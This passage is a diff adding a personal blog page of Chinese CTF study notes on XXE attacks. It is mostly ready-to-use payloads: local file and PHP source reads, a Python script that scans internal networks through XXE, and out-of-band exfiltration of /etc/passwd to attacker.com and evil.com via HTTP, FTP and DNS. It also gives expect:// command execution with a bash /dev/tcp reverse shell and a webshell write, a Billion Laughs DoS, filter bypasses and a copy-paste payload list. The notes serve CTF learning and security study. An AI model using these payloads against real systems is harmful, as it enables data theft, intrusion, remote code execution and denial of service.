+<td><code>/flag</code> <code>/flag.txt</code></td>
+<td>CTF flag</td>
+</tr>
+<tr>
+<td><code>/proc/self/environ</code></td>
+<td>环境变量</td>
+</tr>
+<tr>
+<td><code>/proc/net/arp</code></td>
+<td>ARP 表（内网发现）</td>
+</tr>
+</tbody>
+</table>
+<h4>读 PHP 源码（php://filter 协议）</h4>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM &quot;php://filter/read=convert.base64-encode/resource=/var/www/html/config.php&quot;&gt;
+]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+</code></pre>
+<p>返回 base64，解码后拿到 PHP 源码（含数据库密码等敏感信息）。</p>
+<p><strong>更简洁的写法</strong>（有时 <code>file://</code> 可省略）：</p>
+<pre><code class="language-xml">&lt;!ENTITY xxe SYSTEM &quot;php://filter/read=convert.base64-encode/resource=../../inc/config.inc.php&quot;&gt;
+</code></pre>
+<h4>SSRF / 内网探测</h4>
+<p>/proc/net/fib_trie                                   //路由表</p>
+<p>/proc/net/arp                                         //ARP 缓存表</p>
+<p>通过访问路由表查询网段</p>
+<p><img alt="image-20260731101948392" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260731101948392.png" /></p>
+<pre><code class="language-xml">通过访问路由表查询网段
+&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE root [
+  &lt;!ENTITY xxe SYSTEM &quot;file:///proc/net/fib_trie&quot;&gt;
+]&gt;
+&lt;root&gt;&amp;xxe;&lt;/root&gt;
+</code></pre>
+<p><img alt="image-20260731102025959" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260731102025959.png" /></p>
+<pre><code class="language-xml">通过访问arp缓存表查询同网段已知ip
+&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE root [
+  &lt;!ENTITY xxe SYSTEM &quot;file:///proc/net/arp&quot;&gt;
+]&gt;
+&lt;root&gt;&amp;xxe;&lt;/root&gt;
+</code></pre>
+<p>通过响应差异探测内网存活主机和web服务，这时需要脚本去找到可以响应的内网ip</p>
+<pre><code class="language-HTML">import urllib.request
+import ssl
+import concurrent.futures
+
+# ====================== 用户输入 ======================
+url = input(&quot;请输入 XXE 目标 URL (例: https://xxx.http-ctf2.dasctf.com/doLogin.php): &quot;).strip()
+subnet = input(&quot;请输入要扫描的内网 C 段 (例: 10.42.1): &quot;).strip()
+start = int(input(&quot;起始 IP (默认1): &quot;) or &quot;1&quot;)
+end = int(input(&quot;结束 IP (默认254): &quot;) or &quot;254&quot;)
+threads = int(input(&quot;线程数 (默认15): &quot;) or &quot;15&quot;)
+port = int(input(&quot;目标端口 (默认80): &quot;) or &quot;80&quot;)
+# =====================================================
+
+ctx = ssl.create_default_context()
+ctx.check_hostname = False
+ctx.verify_mode = ssl.CERT_NONE
+
+BASE = url
+if not BASE.startswith(&quot;http&quot;):
+    BASE = &quot;https://&quot; + BASE
+
+def check(ip):
+    payload = f'&lt;!DOCTYPE foo [&lt;!ENTITY xxe SYSTEM &quot;http://{ip}:{port}/&quot;&gt;]&gt;&lt;user&gt;&lt;username&gt;&amp;xxe;&lt;/username&gt;&lt;password&gt;t&lt;/password&gt;&lt;/user&gt;'
+    req = urllib.request.Request(BASE, data=payload.encode(),
+        headers={&quot;Content-Type&quot;: &quot;application/xml;charset=utf-8&quot;}, method=&quot;POST&quot;)
+    try:
+        resp = urllib.request.urlopen(req, timeout=3, context=ctx)
+        body = resp.read().decode(errors=&quot;ignore&quot;)
+        if &quot;Connection refused&quot; not in body and &quot;failed to open stream&quot; not in body and &quot;No route&quot; not in body:
+            return (ip, port, body[:500])
+    except:
+        pass
+    return None
+
+ips = [f&quot;{subnet}.{i}&quot; for i in range(start, end + 1)]
+found = []
+
+print(f&quot;\n开始扫描 {subnet}.{start} ~ {subnet}.{end} 共 {len(ips)} 个 IP，{threads} 线程...\n&quot;)
+
+with concurrent.futures.ThreadPoolExecutor(max_workers=threads) as ex:
+    futures = {ex.submit(check, ip): ip for ip in ips}
+    for f in concurrent.futures.as_completed(futures):
+        result = f.result()
+        if result:
+            print(f&quot;[FOUND] {result[0]}:{result[1]} -&gt; {result[2]}&quot;)
+            found.append(result[0])
+
+print(&quot;\n扫描完成。&quot;)
+if found:
+    print(f&quot;响应的IP ({len(found)} 个):&quot;)
+    for ip in found:
+        print(f&quot;  {ip}&quot;)
+else:
+    print(&quot;未发现存活主机。&quot;)
+
+</code></pre>
+<p><img alt="image-20260731102332479" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260731102332479.png" /></p>
+<h3>3.2 无回显 XXE</h3>
+<h4>Blind XXE — 参数实体 + HTTP 外带（OOB）</h4>
+<p>在 Blind XXE 中，<strong>参数实体（<code>%name;</code>）是核心</strong>。普通实体 <code>&amp;xxe;</code> 只能用在 XML 文档内容中，无法在 DTD 内部嵌套构造"先读文件、再把内容拼进 URL 发出去"的链式操作。</p>
+<pre><code class="language-xml">&lt;!-- 这种写法行不通：普通实体不能在 DTD 内部再定义其他实体 --&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY file SYSTEM &quot;file:///etc/passwd&quot;&gt;
+  &lt;!ENTITY send SYSTEM &quot;http://evil.com/?data=&amp;file;&quot;&gt;  ← 这里 &amp;file; 在 DTD 内部，不行！
+]&gt;
+</code></pre>
+<p><strong>参数实体 <code>%</code> 的作用</strong>就是在 DTD 内部完成"读文件 → 构造外带 URL → 发送"的调用链：</p>
+<pre><code>外部参数实体 (%remote) 从 VPS 拉取 evil.dtd
+  → evil.dtd 中的参数实体 (%file) 读取本地文件内容
+    → 参数实体 (%start) 动态生成一个普通实体 (send)，把文件内容拼入 URL
+      → 普通实体 (&amp;send;) 在 XML 内容中触发 HTTP 外带请求
+</code></pre>
+<h4>完整 OOB 流程（HTTP 协议）</h4>
+<h5><strong>第一步：攻击者 VPS 上部署 <code>evil.dtd</code></strong></h5>
+<pre><code class="language-xml">&lt;!ENTITY % file SYSTEM &quot;php://filter/read=convert.base64-encode/resource=file:///etc/passwd&quot;&gt;
+&lt;!ENTITY % start &quot;&lt;!ENTITY &amp;#x25; send SYSTEM 'http://attacker.com/?data=%file;'&gt;&quot;&gt;
+%start;
+</code></pre>
+<blockquote>
+<p><strong><code>&amp;#x25;</code> 的作用</strong>：在参数实体内部，字面的 <code>%</code> 会被 XML 解析器误认为是新的参数实体开始标记。用 <code>&amp;#x25;</code>（即 <code>%</code> 的 HTML 实体编码）代替，解析器会先把它还原为 <code>%</code>，再继续解析后面的内容。</p>
+</blockquote>
+<h5><strong>第二步：向受害者提交 Payload</strong></h5>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE data [
+  &lt;!ENTITY % remote SYSTEM &quot;http://attacker.com/evil.dtd&quot;&gt;
+  %remote;
+  %start;
+  %send;
+]&gt;
+&lt;data&gt;&amp;send;&lt;/data&gt;
+</code></pre>
+<h5><strong>第三步：VPS 开启监听</strong></h5>
+<pre><code class="language-bash"># 方式一：Python HTTP Server（推荐，能看到完整请求 URL）
+python3 -m http.server 80
+
+# 方式二：netcat
+nc -lvnp 80
+
+# 方式三：Burp Collaborator（无需自建 VPS）
+</code></pre>
+<h5><strong>第四步：攻击全过程拆解</strong></h5>
+<pre><code>1. XML 解析器读取 Payload，遇到 %remote; 参数实体
+2. %remote 是外部参数实体，解析器向 http://attacker.com/evil.dtd 发起 HTTP 请求
+3. 解析器下载 evil.dtd，将其内容嵌入当前 DTD
+4. evil.dtd 中定义了 %file 参数实体（读取 /etc/passwd）
+5. evil.dtd 中定义了 %start 参数实体（动态生成一个普通实体 send）
+   — send 的内容是：http://attacker.com/?data=&lt;base64编码的文件内容&gt;
+6. %start; 触发后，send 实体被注册到 DTD
+7. &amp;send; 在 XML 文档内容中被引用，解析器发送 HTTP 外带请求
+8. VPS 日志中出现：GET /?data=cm9vdDp4OjA6MDpyb290Oi9yb290Oi9iaW4vYmFzaA==
+9. 对 base64 数据解码，拿到 /etc/passwd 内容
+</code></pre>
+<h4>不用 php://filter 的简化 OOB</h4>
+<p><code>php://filter</code> 在参数实体中有时不稳定。可以用 <code>file://</code> 直接读文件 + <code>ftp://</code> 外带：</p>
+<p><strong>evil.dtd（FTP 版本）</strong>：</p>
+<pre><code class="language-xml">&lt;!ENTITY % file SYSTEM &quot;file:///etc/passwd&quot;&gt;
+&lt;!ENTITY % start &quot;&lt;!ENTITY &amp;#x25; send SYSTEM 'ftp://attacker.com:2121/%file;'&gt;&quot;&gt;
+%start;
+</code></pre>
+<p>FTP 协议的优点：<strong>不会因换行符截断 URL</strong>，因为 FTP URL 中的数据部分作为路径传输，换行不影响。</p>
+<h4>DNS 外带（适合防火墙限制 HTTP 出站时）</h4>
+<p>当目标只能做 DNS 查询时，把文件内容编码到 DNS 请求的子域名中：</p>
+<p><strong>evil.dtd（DNS 版本）</strong>：</p>
+<pre><code class="language-xml">&lt;!ENTITY % file SYSTEM &quot;file:///etc/hostname&quot;&gt;
+&lt;!ENTITY % start &quot;&lt;!ENTITY &amp;#x25; send SYSTEM 'http://%file;.attacker.com/'&gt;&quot;&gt;
+%start;
+</code></pre>
+<p>VPS 用 <code>tcpdump</code> 抓 DNS 请求：</p>
+<pre><code class="language-bash">tcpdump -i eth0 udp port 53 -v
+</code></pre>
+<p>或使用在线 DNSLog 平台（如 ceye.io）。</p>
+<blockquote>
+<p><strong>限制</strong>：DNS 标签最大 63 字符，且只允许字母数字和短横线。长文件内容需要分段多次请求。</p>
+</blockquote>
+<h3>3.3 基于错误的 XXE</h3>
+<p><strong>原理</strong>：触发 XML 解析错误，错误消息中泄露文件内容。</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY % file SYSTEM &quot;file:///etc/passwd&quot;&gt;
+  &lt;!ENTITY % eval &quot;&lt;!ENTITY % error SYSTEM 'file:///nonexistent/%file;'&gt;&quot;&gt;
+  %eval;
+  %error;
+]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+</code></pre>
+<p>文件内容会出现在 PHP Warning 中：<code>file:///nonexistent/root:x:0:0... not found</code></p>
+<h3>3.4 XInclude 攻击</h3>
+<p><strong>适用场景</strong>：可控 XML 数据内容，但<strong>==无法控制 <code>DOCTYPE</code>==</strong>。</p>
+<pre><code class="language-xml">&lt;foo xmlns:xi=&quot;http://www.w3.org/2001/XInclude&quot;&gt;
+  &lt;xi:include href=&quot;file:///etc/passwd&quot; parse=&quot;text&quot;/&gt;
+&lt;/foo&gt;
+</code></pre>
+<p><strong>PHP 必要条件</strong>：</p>
+<pre><code class="language-php">$dom = new DOMDocument();
+$dom-&gt;loadXML($xml);
+$dom-&gt;xinclude();  // ← 必须调用 xinclude() 才会解析 XInclude 指令
+</code></pre>
+<blockquote>
+<p><strong>DOCTYPE 过滤绕过</strong>：如果 WAF 屏蔽 <code>&lt;!DOCTYPE</code> 关键字但存在拼写错误（如 <code>&lt;!DOCYPT</code>），直接无视过滤，继续用普通 DTD。</p>
+</blockquote>
+<h3>3.5 SVG 文件上传 XXE</h3>
+<p><strong>场景</strong>：网站允许上传 SVG 并将 SVG 渲染为 PNG/处理元数据。</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;
+]&gt;
+&lt;svg xmlns=&quot;http://www.w3.org/2000/svg&quot; width=&quot;200&quot; height=&quot;200&quot;&gt;
+  &lt;text x=&quot;10&quot; y=&quot;20&quot; font-size=&quot;16&quot;&gt;&amp;xxe;&lt;/text&gt;
+&lt;/svg&gt;
+</code></pre>
+<p><strong>Python CairoSVG 实战绕过 defusedxml</strong>（xxe08 靶场）：</p>
+<pre><code class="language-python"># 关键源码 — 禁用了 defusedxml 的防护
+defused_entity_decl = None
+defused_external_entity_ref_handler = external_handler
+
+def external_handler(parser, context, base, sysid, pubid):
+    data = urllib.request.urlopen(sysid).read()  # 发起请求，file:// 也可以
+    return resolved
+</code></pre>
+<h3>3.6 RCE via expect:// — 利用 expect 扩展执行系统命令</h3>
+<p><code>expect://</code> 协议是 PHP <code>expect</code> 扩展提供的流包装器，允许<strong>直接通过 URL 流调用系统命令</strong>。当 XML 解析器启用了外部实体加载时，<code>expect://id</code> 等同于执行 <code>system("id")</code>。</p>
+<h4>3.6.1 基础 Payload</h4>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE ANY [
+  &lt;!ENTITY xxe SYSTEM &quot;expect://id&quot;&gt;
+]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+</code></pre>
+<p>回显 <code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code>。</p>
+<h4>3.6.2 常见命令 Payload</h4>
+<pre><code class="language-xml">&lt;!-- 查看当前用户 --&gt;
+&lt;!ENTITY xxe SYSTEM &quot;expect://id&quot;&gt;
+
+&lt;!-- 列出目录 --&gt;
+&lt;!ENTITY xxe SYSTEM &quot;expect://ls -la /var/www/html&quot;&gt;
+
+&lt;!-- 读取 flag --&gt;
+&lt;!ENTITY xxe SYSTEM &quot;expect://cat /flag&quot;&gt;
+
+&lt;!-- 查找 flag 文件 --&gt;
+&lt;!ENTITY xxe SYSTEM &quot;expect://find / -name '*flag*' 2&gt;/dev/null&quot;&gt;
+
+&lt;!-- 反弹 shell（需先 VPS 监听 nc -lvnp 7777） --&gt;
+&lt;!ENTITY xxe SYSTEM &quot;expect://bash -c 'bash -i &gt;&amp; /dev/tcp/attacker.com/7777 0&gt;&amp;1'&quot;&gt;
+
+&lt;!-- 写入 webshell --&gt;
+&lt;!ENTITY xxe SYSTEM &quot;expect://echo '&lt;?=@eval(\$_POST[1]);?&gt;' &gt; /var/www/html/shell.php&quot;&gt;
+</code></pre>
+<h3>3.7 DOCX/Office 文件 XXE</h3>
+<table>
+<thead>
+<tr>
+<th>文件格式</th>
+<th>本质</th>
+<th>XML 位置</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>.docx</code></td>
+<td>ZIP 压缩包</td>
+<td><code>word/document.xml</code></td>
+</tr>
+<tr>
+<td><code>.xlsx</code></td>
+<td>ZIP 压缩包</td>
+<td><code>xl/workbook.xml</code></td>
+</tr>
+<tr>
+<td><code>.odt</code></td>
+<td>ZIP 压缩包</td>
+<td><code>content.xml</code></td>
+</tr>
+</tbody>
+</table>
+<p><strong>利用流程</strong>：</p>
+<pre><code>1. 解压 .docx 文件
+2. 在 word/document.xml 中注入 XXE payload
+3. 重新打包为 .zip → 改名为 .docx
+4. 上传 → 触发服务器端解析
+</code></pre>
+<h3>3.8 Billion Laughs（实体炸弹 / DoS）</h3>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE lolz [
+  &lt;!ENTITY lol &quot;lol&quot;&gt;
+  &lt;!ENTITY lol2 &quot;&amp;lol;&amp;lol;&amp;lol;&amp;lol;&amp;lol;&amp;lol;&amp;lol;&amp;lol;&amp;lol;&amp;lol;&quot;&gt;
+  &lt;!ENTITY lol3 &quot;&amp;lol2;&amp;lol2;&amp;lol2;&amp;lol2;&amp;lol2;&amp;lol2;&amp;lol2;&amp;lol2;&amp;lol2;&amp;lol2;&quot;&gt;
+  ...
+  &lt;!ENTITY lol9 &quot;&amp;lol8;&amp;lol8;&amp;lol8;&amp;lol8;&amp;lol8;&amp;lol8;&amp;lol8;&amp;lol8;&amp;lol8;&amp;lol8;&quot;&gt;
+]&gt;
+&lt;lolz&gt;&amp;lol9;&lt;/lolz&gt;
+</code></pre>
+<p>递归展开后占用数 GB 内存，服务器直接 OOM。</p>
+<hr />
+<h2>四、过滤与绕过</h2>
+<h3>4.1 常见过滤规则与绕过</h3>
+<h4>4.1.1 过滤 <code>file://</code></h4>
+<pre><code class="language-php">// WAF 正则
+preg_match('/file:\/\//i', $xml)
+</code></pre>
+<p><strong>绕过方案 A — php://filter</strong>：</p>
+<pre><code class="language-xml">&lt;!ENTITY xxe SYSTEM &quot;php://filter/read=convert.base64-encode/resource=/var/www/html/config.php&quot;&gt;
+</code></pre>
+<p><strong>绕过方案 B — 大小写</strong>：</p>
+<pre><code class="language-xml">&lt;!ENTITY xxe SYSTEM &quot;FILE:///etc/passwd&quot;&gt;
+&lt;!ENTITY xxe SYSTEM &quot;File:///etc/passwd&quot;&gt;
+</code></pre>
+<h4>4.1.2 过滤 <code>file://</code> + <code>php://</code></h4>
+<pre><code class="language-php">preg_match('/file:\/\/|php:\/\//i', $xml)
+</code></pre>
+<p><strong>绕过方案 — 外部 DTD 参数实体</strong>：将文件读取转移到外部 DTD 中（<code>evil.dtd</code> 不在过滤范围内）。</p>
+<pre><code class="language-xml">&lt;!-- 提交的 payload --&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY % dtd SYSTEM &quot;http://evil.com/evil.dtd&quot;&gt;
+  %dtd;
+]&gt;
+&lt;foo&gt;&amp;send;&lt;/foo&gt;
+
+&lt;!-- evil.dtd 内容 — 这里随便用 file:// --&gt;
+&lt;!ENTITY % file SYSTEM &quot;file:///etc/passwd&quot;&gt;
+&lt;!ENTITY % start &quot;&lt;!ENTITY &amp;#x25; send SYSTEM 'http://evil.com/?d=%file;'&gt;&quot;&gt;
+%start;
+</code></pre>
+<h4>4.1.3 过滤 <code>file://</code> + <code>http://</code> + <code>php://</code></h4>
+<pre><code class="language-php">preg_match('/file:\/\/|http:\/\/|php:\/\//i', $xml)
+</code></pre>
+<p><strong>绕过方案 — <code>expect://</code></strong>（需 PHP expect 扩展）：</p>
+<pre><code class="language-xml">&lt;!ENTITY xxe SYSTEM &quot;expect://id&quot;&gt;
+</code></pre>
+<p><strong>或 — XInclude</strong>（不依赖 DOCTYPE）：</p>
+<pre><code class="language-xml">&lt;foo xmlns:xi=&quot;http://www.w3.org/2001/XInclude&quot;&gt;
+  &lt;xi:include href=&quot;file:///flag&quot; parse=&quot;text&quot;/&gt;
+&lt;/foo&gt;
+</code></pre>
+<h4>4.1.4 过滤 <code>DOCTYPE</code></h4>
+<pre><code class="language-php">preg_match('/DOCTYPE/i', $xml)
+</code></pre>
+<p><strong>绕过方案 — XInclude</strong>：</p>
+<pre><code class="language-xml">&lt;foo xmlns:xi=&quot;http://www.w3.org/2001/XInclude&quot;&gt;
+  &lt;xi:include href=&quot;file:///flag&quot; parse=&quot;text&quot;/&gt;
+&lt;/foo&gt;
+</code></pre>
+<blockquote>
+<p><strong>注意</strong>：如果正则拼写错误（如 <code>/&lt;!DOCYPT/i</code>），直接无视这个过滤，继续用普通 DTD。</p>
+</blockquote>
+<h4>4.1.5 过滤 <code>&lt;</code> <code>&gt;</code> 导致回显乱码</h4>
+<p>当输出经过 <code>htmlspecialchars()</code> 编码，<code>&lt;</code> 变 <code>&amp;lt;</code> 时，用 <strong>CDATA</strong> 包裹文件内容：</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY % start &quot;&lt;![CDATA[&quot;&gt;
+  &lt;!ENTITY % payload SYSTEM &quot;file:///flag&quot;&gt;
+  &lt;!ENTITY % end &quot;]]&gt;&quot;&gt;
+  &lt;!ENTITY % dtd SYSTEM &quot;http://evil.com/cdata.dtd&quot;&gt;
+  %dtd;
+]&gt;
+&lt;foo&gt;&amp;all;&lt;/foo&gt;
+</code></pre>
+<h3>4.2 绕过总结表</h3>
+<table>
+<thead>
+<tr>
+<th>过滤项</th>
+<th>正则示例</th>
+<th>绕过方法</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>file://</code></td>
+<td><code>/file:\/\//i</code></td>
+<td><code>php://filter</code>、大小写</td>
+</tr>
+<tr>
+<td><code>file://</code> + <code>php://</code></td>
+<td><code>/file:\/\/\|php:\/\//i</code></td>
+<td>外部 DTD 参数实体</td>
+</tr>
+<tr>
+<td><code>file://</code> + <code>http://</code> + <code>php://</code></td>
+<td>三协议全封</td>
+<td><code>expect://</code> 或 XInclude</td>
+</tr>
+<tr>
+<td><code>DOCTYPE</code></td>
+<td><code>/DOCTYPE/i</code></td>
+<td>XInclude (<code>xi:include</code>)</td>
+</tr>
+<tr>
+<td><code>&lt;!DOCTYPE</code> 但拼错</td>
+<td><code>/&lt;!DOCYPT/i</code></td>
+<td>直接无视，继续用 DTD</td>
+</tr>
+<tr>
+<td>回显 HTML 编码乱码</td>
+<td><code>htmlspecialchars</code></td>
+<td>CDATA 包裹</td>
+</tr>
+<tr>
+<td><code>'</code> 单引号被编码</td>
+<td><code>ENT_QUOTES</code></td>
+<td><code>javascript:</code> 伪协议不需引号</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>协议速查表</h2>
+<table>
+<thead>
+<tr>
+<th>协议</th>
+<th>用途</th>
+<th>示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>file://</code></td>
+<td>读取本地文件</td>
+<td><code>file:///etc/passwd</code></td>
+</tr>
+<tr>
+<td><code>http://</code></td>
+<td>SSRF、外带数据</td>
+<td><code>http://vps.com/?d=xxx</code></td>
+</tr>
+<tr>
+<td><code>https://</code></td>
+<td>SSRF（加密）</td>
+<td><code>https://internal-api/</code></td>
+</tr>
+<tr>
+<td><code>php://filter</code></td>
+<td>PHP 文件中转 base64</td>
+<td><code>php://filter/read=convert.base64-encode/resource=/flag</code></td>
+</tr>
+<tr>
+<td><code>expect://</code></td>
+<td>RCE（需 expect 扩展）</td>
+<td><code>expect://id</code></td>
+</tr>
+<tr>
+<td><code>ftp://</code></td>
+<td>外带数据（绕过换行截断）</td>
+<td><code>ftp://vps.com/%file;</code></td>
+</tr>
+<tr>
+<td><code>gopher://</code></td>
+<td>SSRF 任意 TCP 数据包</td>
+<td><code>gopher://10.1.1.1:6379/_*1...</code></td>
+</tr>
+<tr>
+<td><code>jar://</code></td>
+<td>Java 读 jar 内文件</td>
+<td><code>jar:file:///app.jar!/META-INF/</code></td>
+</tr>
+<tr>
+<td><code>data://</code></td>
+<td>data URI 内联数据</td>
+<td><code>data://text/plain;base64,PD89...</code></td>
+</tr>
+</tbody>
+</table>
+<h2><strong>php://filter 可用编码</strong>：</h2>
+<table>
+<thead>
+<tr>
+<th>编码</th>
+<th>语法</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Base64</td>
+<td><code>php://filter/read=convert.base64-encode/resource=/flag</code></td>
+</tr>
+<tr>
+<td>Rot13</td>
+<td><code>php://filter/read=string.rot13/resource=/flag</code></td>
+</tr>
+<tr>
+<td>链式</td>
+<td><code>php://filter/read=convert.base64-encode|string.rot13/resource=/flag</code></td>
+</tr>
+<tr>
+<td>解压缩</td>
+<td><code>php://filter/zlib.deflate/resource=/flag</code></td>
+</tr>
+</tbody>
+</table>
+<h2>通用 Payload 快速复制</h2>
+<pre><code class="language-xml">&lt;!-- ① 基础验证：实体替换 --&gt;
+&lt;!DOCTYPE foo [ &lt;!ENTITY xxe &quot;test&quot;&gt; ]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+
+&lt;!-- ② 读文件：file:// --&gt;
+&lt;!DOCTYPE foo [ &lt;!ENTITY xxe SYSTEM &quot;file:///flag&quot;&gt; ]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+
+&lt;!-- ③ 读源码：php://filter base64 --&gt;
+&lt;!DOCTYPE foo [ &lt;!ENTITY xxe SYSTEM &quot;php://filter/read=convert.base64-encode/resource=/var/www/html/index.php&quot;&gt; ]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+
+&lt;!-- ④ Blind OOB：外部 DTD --&gt;
+&lt;!DOCTYPE data [ &lt;!ENTITY % dtd SYSTEM &quot;http://vps.com/evil.dtd&quot;&gt; %dtd; ]&gt;
+&lt;foo&gt;&amp;send;&lt;/foo&gt;
+
+&lt;!-- ⑤ XInclude：无 DOCTYPE --&gt;
+&lt;foo xmlns:xi=&quot;http://www.w3.org/2001/XInclude&quot;&gt;
+  &lt;xi:include href=&quot;file:///flag&quot; parse=&quot;text&quot;/&gt;
+&lt;/foo&gt;
+
+&lt;!-- ⑥ RCE：expect:// --&gt;
+&lt;!DOCTYPE foo [ &lt;!ENTITY xxe SYSTEM &quot;expect://cat /flag&quot;&gt; ]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+</code></pre>
+            </div>
+        </section>
+    </div>
+    <div class="board-back"><a href="/notes/">← 板块总览</a><a href="/">返回主页</a></div>
+</div>
+</div>
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2025 - 2026 lgb的小站
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;lgb
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <div id="tab-title-config"
+        data-enable="1"
+        data-active-title="lgb的小站"
+        data-active-delay="2600"
+        data-default-title="lgb的小站"
+        data-inactive-title="∑(っ°Д°;)っ诶，不见了"
+        data-inactive-scroll-speed="180" hidden></div>
+    <script>
+        (() => {
+            const cfg = document.getElementById("tab-title-config");
+            if (!cfg || cfg.dataset.enable !== "1") return;
+            const dft = cfg.dataset.defaultTitle || document.title;
+            const act = cfg.dataset.activeTitle || dft;
+            const inact = cfg.dataset.inactiveTitle || dft;
+            const delay = Number(cfg.dataset.activeDelay) || 2600;
+            const speed = Number(cfg.dataset.inactiveScrollSpeed) || 180;
+            let timer = null, idx = 0;
+            function scrollTitle(text) {
+                idx = (idx + 1) % (text.length + 1);
+                document.title = text.substring(idx) + text.substring(0, idx);
+                timer = setTimeout(() => scrollTitle(text), speed);
+            }
+            function stopScroll() { clearTimeout(timer); timer = null; }
+            function onVis() {
+                if (document.hidden) { stopScroll(); scrollTitle(inact); }
+                else { stopScroll(); document.title = act; setTimeout(() => { document.title = dft; }, delay); }
+            }
+            document.addEventListener("visibilitychange", onVis);
+            document.title = dft;
+        })();
+    </script>
+    <script src="/js/main.js"></script>
+    
+    
+
+
+
+
+    
+</body>
+</html>
